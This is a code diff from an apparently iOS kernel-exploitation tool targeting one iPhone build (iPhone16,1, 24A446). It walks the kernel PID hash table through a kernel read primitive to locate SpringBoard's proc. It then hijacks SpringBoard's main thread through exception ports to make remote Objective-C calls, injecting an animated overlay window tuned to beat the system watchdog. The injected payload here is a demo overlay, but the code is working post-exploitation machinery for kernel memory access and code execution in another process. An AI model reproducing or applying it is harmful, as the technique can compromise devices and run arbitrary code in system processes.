@@ -977,9 +977,93 @@ allproc:
     return NO;
 }
 
+/* On iPhone16,1 / 24A446 the live allproc head did not enumerate
+ * SpringBoard, although the PID hash resolved this app and its task.  Walk
+ * the bounded hash table instead and confirm any match with a second lookup
+ * by PID before allowing RemoteCall to use it. */
+static BOOL RCResolveProcByNameInPIDHash(const char *wanted, uint64_t slide,
+                                        uint64_t *procOut, pid_t *pidOut,
+                                        NSError **error) {
+    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    uint64_t descriptor = 0;
+    if (!RCRead64(o->pid_hash_descriptor + slide, &descriptor, error,
+                  @"PID hash descriptor for name lookup")) return NO;
+    unsigned shift = (unsigned)((descriptor >> 48) & 0x3f);
+    uint64_t mask = shift >= 32 && shift <= 63 ? UINT64_MAX >> shift : 0;
+    uint64_t table = descriptor | UINT64_C(0x00ff000000000000);
+    /* The observed 24A446 descriptor has 512 buckets.  A different table
+     * geometry needs its own validation before scanning kernel memory. */
+    if (mask != 0x1ff || !RCIsKernelPointer(table)) {
+        if (error) *error = RCError(24,
+            @"unexpected PID hash geometry for SpringBoard lookup");
+        return NO;
+    }
+    RCLog(gRCProcFindLogger,
+          @"RC DUO PROC-FIND hash_name_begin wanted=%s buckets=%llu table=0x%016llx",
+          wanted, (unsigned long long)(mask + 1),
+          (unsigned long long)table);
+    for (uint64_t bucket = 0; bucket <= mask; ++bucket) {
+        uint64_t rawLink = 0;
+        if (!RCRead64(table + bucket * sizeof(uint64_t), &rawLink, error,
+                      @"PID hash name bucket")) return NO;
+        uint64_t priorLink = 0;
+        for (unsigned chain = 0; rawLink && chain < 24; ++chain) {
+            uint64_t link = RCPointerForAccess(rawLink);
+            if (!RCIsKernelPointer(link) ||
+                link < o->proc_pid_hash_link || link == priorLink) {
+                if (error) *error = RCError(24,
+                    @"invalid PID hash link during name lookup");
+                return NO;
+            }
+            uint64_t proc = link - o->proc_pid_hash_link;
+            char name[17] = {0};
+            uint32_t pid = 0;
+            if (!RCRead(proc + o->proc_name, name, sizeof(name) - 1,
+                        error, @"PID hash proc.p_comm") ||
+                !RCRead32(proc + o->proc_pid, &pid, error,
+                          @"PID hash proc.p_pid")) return NO;
+            if (pid > 1 && pid <= INT32_MAX &&
+                strcmp(name, wanted) == 0) {
+                uint64_t confirmed = 0;
+                if (!RCResolveProcByPID((pid_t)pid, slide, &confirmed,
+                                        error)) return NO;
+                if (confirmed != proc) {
+                    if (error) *error = RCError(24,
+                        @"PID hash name and PID lookups disagreed");
+                    return NO;
+                }
+                RCLog(gRCProcFindLogger,
+                      @"RC DUO PROC-FIND hash_name_hit name=%s pid=%u bucket=%llu chain=%u proc=0x%016llx",
+                      wanted, pid, (unsigned long long)bucket, chain,
+                      (unsigned long long)proc);
+                *procOut = proc;
+                if (pidOut) *pidOut = (pid_t)pid;
+                return YES;
+            }
+            priorLink = link;
+            if (!RCRead64(link, &rawLink, error,
+                          @"PID hash name next")) return NO;
+        }
+        if (rawLink) {
+            if (error) *error = RCError(24,
+                @"PID hash chain exceeded name lookup limit");
+            return NO;
+        }
+    }
+    if (error) *error = RCError(24, [NSString stringWithFormat:
+        @"process %s was absent from PID hash", wanted]);
+    return NO;
+}
+
 static BOOL RCResolveProcByName(const char *wanted, uint64_t slide,
                                 uint64_t *procOut, pid_t *pidOut,
                                 NSError **error) {
+    if (wanted && strcmp(wanted, "SpringBoard") == 0 &&
+        KRWDuoSystemValueEquals("hw.machine", "iPhone16,1") &&
+        KRWDuoSystemValueEquals("kern.osversion", "24A446")) {
+        return RCResolveProcByNameInPIDHash(wanted, slide, procOut,
+                                            pidOut, error);
+    }
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
     uint64_t raw = 0;
     if (!wanted || !*wanted ||
@@ -9196,6 +9280,12 @@ static BOOL RCDuoRunOverlay(
     uint64_t targetOriginalOptions, mach_port_t exceptionPort,
     RCDuoExceptionMessage *pending, BOOL *pendingActive,
     void (^progress)(NSInteger), krw_log_block_t logger, NSError **error) {
+    const BOOL fastMotionOverlay =
+        KRWDuoSystemValueEquals("hw.machine", "iPhone16,1") &&
+        KRWDuoSystemValueEquals("kern.osversion", "24A446");
+    if (fastMotionOverlay) {
+        RCLog(logger, @"RC DUO OVERLAY plan=fast-motion path=position reason=SpringBoard-watchdog-budget");
+    }
     uint64_t objcMsgSend = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT,
                                                          "objc_msgSend");
     uint64_t mallocFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "malloc");
@@ -9230,10 +9320,11 @@ static BOOL RCDuoRunOverlay(
         signer, "UIImageSymbolConfiguration");
     uint64_t stringClass = RCDuoClass(signer, "NSString");
     uint64_t numberClass = RCDuoClass(signer, "NSNumber");
+    uint64_t valueClass = RCDuoClass(signer, "NSValue");
     uint64_t animationClass = RCDuoClass(signer, "CABasicAnimation");
     uint64_t timingClass = RCDuoClass(signer, "CAMediaTimingFunction");
     if (!appClass || !windowClass || !imageClass || !imageViewClass ||
-        !stringClass || !numberClass || !animationClass) {
+        !stringClass || !numberClass || !valueClass || !animationClass) {
         if (error) *error = RCError(165, @"UIKit class resolution failed");
         return NO;
     }
@@ -9245,7 +9336,8 @@ static BOOL RCDuoRunOverlay(
             signer, linearName, NO, &linearName, error,
             @"kCAMediaTimingFunctionLinear")) return NO;
     NSString *imagePath = [NSBundle.mainBundle
-        pathForResource:@"revealer_squircle" ofType:@"png"];
+        pathForResource:fastMotionOverlay ? @"revealer_squircle@2x" :
+                                      @"revealer_squircle" ofType:@"png"];
     if (!imagePath.length) {
         if (error) *error = RCError(166, @"overlay image is missing");
         return NO;
@@ -9259,16 +9351,37 @@ static BOOL RCDuoRunOverlay(
     memcpy(table, path, pathLength);
     length = pathLength;
 #define RC_DUO_APPEND_TEXT(variable, text) \
-    size_t variable = length; \
+    variable = length; \
     memcpy(table + length, text, sizeof(text)); \
     length += sizeof(text)
-    RC_DUO_APPEND_TEXT(offsetKeyX, "position.x");
-    RC_DUO_APPEND_TEXT(offsetKeyY, "position.y");
-    RC_DUO_APPEND_TEXT(offsetKeyBX, "x");
-    RC_DUO_APPEND_TEXT(offsetKeyBY, "y");
-    RC_DUO_APPEND_TEXT(offsetDurationX, "2.4");
-    RC_DUO_APPEND_TEXT(offsetDurationY, "3.2");
-    RC_DUO_APPEND_TEXT(offsetStar, "star.fill");
+    size_t offsetKeyX = 0, offsetKeyY = 0, offsetKeyBX = 0;
+    size_t offsetKeyBY = 0, offsetDurationX = 0, offsetDurationY = 0;
+    size_t offsetStar = 0, offsetMotionPoint = 0, offsetMotionType = 0;
+    if (fastMotionOverlay) {
+        RC_DUO_APPEND_TEXT(offsetKeyX, "position");
+        RC_DUO_APPEND_TEXT(offsetDurationX, "2.4");
+        RC_DUO_APPEND_TEXT(offsetStar, "star.fill");
+        length = (length + 7) & ~(size_t)7;
+        offsetMotionPoint = length;
+        CGPoint destination = {325.0, 617.0};
+        if (length + sizeof(destination) > sizeof(table)) return NO;
+        memcpy(table + length, &destination, sizeof(destination));
+        length += sizeof(destination);
+        const char *pointType = @encode(CGPoint);
+        size_t typeLength = strlen(pointType) + 1;
+        if (length + typeLength > sizeof(table)) return NO;
+        offsetMotionType = length;
+        memcpy(table + length, pointType, typeLength);
+        length += typeLength;
+    } else {
+        RC_DUO_APPEND_TEXT(offsetKeyX, "position.x");
+        RC_DUO_APPEND_TEXT(offsetKeyY, "position.y");
+        RC_DUO_APPEND_TEXT(offsetKeyBX, "x");
+        RC_DUO_APPEND_TEXT(offsetKeyBY, "y");
+        RC_DUO_APPEND_TEXT(offsetDurationX, "2.4");
+        RC_DUO_APPEND_TEXT(offsetDurationY, "3.2");
+        RC_DUO_APPEND_TEXT(offsetStar, "star.fill");
+    }
 #undef RC_DUO_APPEND_TEXT
     if (length > sizeof(table)) return NO;
 
@@ -9334,7 +9447,8 @@ static BOOL RCDuoRunOverlay(
             "setUserInteractionEnabled:", 1, 0, 0, 0, 0, NULL, logger,
             error)) return NO;
 
-    if (!RCDuoRemotePhasePause(signer, targetThread, targetOriginalOptions,
+    if (!fastMotionOverlay && !RCDuoRemotePhasePause(
+            signer, targetThread, targetOriginalOptions,
             exceptionPort, pending, pendingActive,
             RCDuoOverlayPhasePauseSeconds, difftimeFn, runLoopFn,
             runLoopMode, logger, error, @"phase-1")) return NO;
@@ -9378,7 +9492,7 @@ static BOOL RCDuoRunOverlay(
     }
     if (!image) return NO;
     uint64_t cgImage = 0;
-    if (!RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
+    if (!fastMotionOverlay && !RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
             exceptionPort, pending, pendingActive, objcMsgSend, image,
             "CGImage", 0, 0, 0, 0, 0, &cgImage, logger, error)) return NO;
     if (cgImage) {
@@ -9409,6 +9523,73 @@ static BOOL RCDuoRunOverlay(
         !RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
             exceptionPort, pending, pendingActive, objcMsgSend, imageView,
             "layer", 0, 0, 0, 0, 0, &layer, logger, error)) return NO;
+
+    if (fastMotionOverlay) {
+        /* One CGPoint animation gives two-dimensional motion with one
+         * CoreAnimation object.  This keeps the main-thread hijack below
+         * the watchdog window observed on this exact build. */
+        uint64_t key = 0, animation = 0, destination = 0;
+        if (!RCDuoRemoteMessage(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, objcMsgSend, stringClass,
+                "stringWithUTF8String:", 1, buffer + offsetKeyX,
+                0, 0, 0, &key, logger, error) || !key ||
+            !RCDuoRemoteMessage(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, objcMsgSend, animationClass,
+                "animationWithKeyPath:", 1, key, 0, 0, 0,
+                &animation, logger, error) || !animation ||
+            !RCDuoRemoteMessage(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, objcMsgSend, valueClass,
+                "valueWithBytes:objCType:", 2,
+                buffer + offsetMotionPoint, buffer + offsetMotionType,
+                0, 0, &destination, logger, error) || !destination ||
+            !RCDuoRemoteMessage(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, objcMsgSend, animation,
+                "setToValue:", 1, destination, 0, 0, 0,
+                NULL, logger, error)) return NO;
+        arguments[0] = buffer + offsetDurationX;
+        if (!RCDuoRemoteDispatch(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, atofFn, arguments, 1, NULL, 0,
+                NULL, logger, error, @"duration-motion") ||
+            !RCDuoRemoteMessage(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, objcMsgSend, animation,
+                "setDuration:", 0, 0, 0, 0, 0, NULL, logger, error))
+            return NO;
+        arguments[0] = 1000000000;
+        arguments[1] = 0;
+        if (!RCDuoRemoteDispatch(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, difftimeFn, arguments, 2, NULL, 0,
+                NULL, logger, error, @"repeat-duration-motion") ||
+            !RCDuoRemoteMessage(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, objcMsgSend, animation,
+                "setRepeatDuration:", 0, 0, 0, 0, 0,
+                NULL, logger, error) ||
+            !RCDuoRemoteMessage(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, objcMsgSend, animation,
+                "setAutoreverses:", 1, 1, 0, 0, 0,
+                NULL, logger, error) ||
+            !RCDuoRemoteMessage(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, objcMsgSend, layer,
+                "addAnimation:forKey:", 2, animation, 0, 0, 0,
+                NULL, logger, error)) return NO;
+        if (!RCDuoRemoteMessage(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending,
+                pendingActive, objcMsgSend, window, "setHidden:", 1, 0,
+                0, 0, 0, NULL, logger, error)) return NO;
+        RCLog(logger,
+              @"RC DUO CALL overlay=PASS mode=fast-motion window=0x%016llx image_view=0x%016llx restore=outer-run-loop",
+              window, imageView);
+        return YES;
+    }
 
     uint64_t keyX = 0, keyY = 0, animationX = 0;
     uint64_t number50 = 0, number325 = 0;
@@ -9645,6 +9826,20 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
     readSessionOpen = YES;
     if (!RCResolveProcByPID(getpid(), info.kernelSlide, &selfProc,
                             &operationError)) goto cleanup;
+    if (KRWDuoSystemValueEquals("hw.machine", "iPhone16,1") &&
+        KRWDuoSystemValueEquals("kern.osversion", "24A446")) {
+        char selfName[17] = {0};
+        if (!RCRead(selfProc + o->proc_name, selfName,
+                    sizeof(selfName) - 1, &operationError,
+                    @"self proc.p_comm preflight")) goto cleanup;
+        RCLog(logger, @"RC DUO PROC-FIND self_name=%s pid=%d",
+              selfName, getpid());
+        if (strcmp(selfName, "Demo") != 0) {
+            operationError = RCError(24,
+                @"self proc.p_comm offset did not resolve Demo");
+            goto cleanup;
+        }
+    }
     if (springBoardPID > 1) {
         if (!RCResolveProcByPID(springBoardPID, info.kernelSlide,
                                 &targetProc, &operationError)) goto cleanup;
